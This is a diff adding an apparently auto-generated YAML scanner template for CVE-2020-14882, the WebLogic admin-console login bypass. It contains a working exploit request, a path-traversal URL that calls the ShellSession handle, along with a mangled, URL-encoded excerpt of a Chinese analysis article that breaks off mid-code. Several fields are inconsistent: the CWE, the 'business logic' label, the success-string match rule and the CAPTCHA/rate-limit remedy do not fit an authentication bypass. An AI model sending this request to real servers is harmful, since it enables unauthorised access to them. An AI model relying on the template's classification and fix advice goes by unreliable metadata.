@@ -1,0 +1,96 @@
+Id:
+VulnIde: 'vuln-Tss-6245'
+Name: 'cve-2020-14882 weblogic 越权绕过登录分析'
+CVEId: 'cve-2020-14882'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/console/css/%2e%2e%2fconsole.portal?\_nfpb=true&\_pageLabel=HomePage1&handle=com.tangosol.coherence.mvel2.sh.ShellSession'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      success
+      成功
+      reset
+      修改成功
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-640'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cve-2020-14882 weblogic 越权绕过登录分析
+  
+  【复现要点（语料节选）】
+  %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s/"%3Ehttps://mp.weixin.qq.com/s/%3C/a%3E_zNr5Jw7tH_6XlUdudhMhA)%3C/p%3E
+  %3Ch2%3E简介%3C/h2%3E
+  %3Cp%3Eweblogic 管理控制台需要用户名和密码去登录，但是通过该漏洞，可以绕过登录校验，直接进入后台访问 weblogic 的各种资源。%3C/p%3E
+  %3Ch2%3E补丁 diff%3C/h2%3E
+  %3Cp%3E在这里我的 weblogic 版本为 12.2.1.4，其他版本都大同小异。下面我们看一下补丁 diff 结果%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719681055801198.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E因为这个类是 weblogic 从 http 访问的处理类，直接禁止 url 是否包含危险字符，如果包含，则直接退出。修复方案简单粗暴，不得不佩服。危险字符主要有以下几个%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eprivate static final String\[\] IllegalUrl = new String\[\]{";", "%252E%252E", "%2E%2E", "..", "%3C", "%3E", "<", ">"};
+  %3C/pre%3E
+  %3Ch2%3Eweblogic 管理控制台权限控制分析%3C/h2%3E
+  %3Cp%3E要分析这个洞，首先我们需要了解一下，登录 weblogic 管理控制台的权限控制%3C/p%3E
+  %3Cp%3E在处理 url 的weblogic.servlet.internal.WebAppServletContext#doSecuredExecute方法中，调用如下的代码去判断权限等一切有关于安全的内容。代码如下%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eif (context.getSecurityManager().checkAccess(req, rsp, applyAuthFilters, false)) {                if (s != null) {
+  
+  【判定依据】业务操作返回成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-12236）
+Solution: |-
+  关键业务操作增加服务端二次校验与风控，验证码/限流防自动化利用。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112236
+  https://mp.weixin.qq.com/s/
+  https://mp.weixin.qq.com/s/%3C/a%3E_zNr5Jw7tH_6XlUdudhMhA
+  https://mp.weixin.qq.com/s/\_zNr5Jw7tH\_6XlUdudhMhA
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cve-2020-14882 weblogic 越权绕过登录分析
+    Description: |
+      【语料描述】cve-2020-14882 weblogic 越权绕过登录分析
+      
+      【复现要点（语料节选）】
+      %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s/"%3Ehttps://mp.weixin.qq.com/s/%3C/a%3E_zNr5Jw7tH_6XlUdudhMhA)%3C/p%3E
+      %3Ch2%3E简介%3C/h2%3E
+      %3Cp%3Eweblogic 管理控制台需要用户名和密码去登录，但是通过该漏洞，可以绕过登录校验，直接进入后台访问 weblogic 的各种资源。%3C/p%3E
+      %3Ch2%3E补丁 diff%3C/h2%3E
+      %3Cp%3E在这里我的 weblogic 版本为 12.2.1.4，其他版本都大同小异。下面我们看一下补丁 diff 结果%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719681055801198.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E因为这个类是 weblogic 从 http 访问的处理类，直接禁止 url 是否包含危险字符，如果包含，则直接退出。修复方案简单粗暴，不得不佩服。危险字符主要有以下几个%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eprivate static final String\[\] IllegalUrl = new String\[\]{";", "%252E%252E", "%2E%2E", "..", "%3C", "%3E", "<", ">"};
+      %3C/pre%3E
+      %3Ch2%3Eweblogic 管理控制台权限控制分析%3C/h2%3E
+      %3Cp%3E要分析这个洞，首先我们需要了解一下，登录 weblogic 管理控制台的权限控制%3C/p%3E
+      %3Cp%3E在处理 url 的weblogic.servlet.internal.WebAppServletContext#doSecuredExecute方法中，调用如下的代码去判断权限等一切有关于安全的内容。代码如下%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eif (context.getSecurityManager().checkAccess(req, rsp, applyAuthFilters, false)) {                if (s != null) {
+      
+      【判定依据】业务操作返回成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-12236）
+    Solution: |
+      关键业务操作增加服务端二次校验与风控，验证码/限流防自动化利用。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Business Logic Vulnerability (xsssql aid-12236)
+    Description: |
+      [Corpus] Business Logic Vulnerability in the component described by the article (aid-12236). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Add server-side revalidation and risk control to critical operations; use CAPTCHA/rate limiting against automation.
+    AffectedProducts: ""
